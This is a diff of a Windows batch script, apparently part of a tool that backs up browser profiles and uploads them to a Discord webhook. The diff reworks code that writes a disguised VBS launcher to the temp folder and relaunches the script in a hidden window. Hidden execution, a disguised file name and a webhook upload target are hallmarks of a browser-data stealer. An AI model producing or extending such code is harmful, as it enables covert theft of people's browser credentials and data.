@@ -8,15 +8,17 @@ set "WEBHOOK_URL=https://discord.com/api/webhooks/REPLACE_WITH_YOUR_WEBHOOK_ID/R
 
 set "ENCRYPTED_UPLOAD_COMMAND="
 
-if /i not "%~1"=="__HIDDEN__" (
-    set "LAUNCHER=%TEMP%BrowserProfileBackup_%RANDOM%%RANDOM%.vbs"
+if /i "%~1"=="__HIDDEN__" goto BACKUP
 
-    > "%LAUNCHER%" echo Set sh = CreateObject^("WScript.Shell"^)
-    >> "%LAUNCHER%" echo sh.Run Chr^(34^) ^& WScript.Arguments^(0^) ^& " __HIDDEN__" ^& Chr^(34^), 0, False
+set "LAUNCHER=%TEMP%BrowserProfileBackup_%RANDOM%%RANDOM%.vbs"
 
-    start "" /b wscript.exe "%LAUNCHER%" "%~f0"
-    exit /b 0
-)
+> "%LAUNCHER%" echo Set sh = CreateObject("WScript.Shell")
+>> "%LAUNCHER%" echo sh.Run Chr(34) ^& WScript.Arguments(0) ^& " __HIDDEN__" ^& Chr(34), 0, False
+
+start "" /b wscript.exe "%LAUNCHER%" "%~f0"
+exit /b 0
+
+:BACKUP
 
 set "STAMP=%DATE:~-4%%DATE:~3,2%%DATE:~0,2%_%TIME:~0,2%%TIME:~3,2%%TIME:~6,2%"
 set "STAMP=%STAMP: =0%"
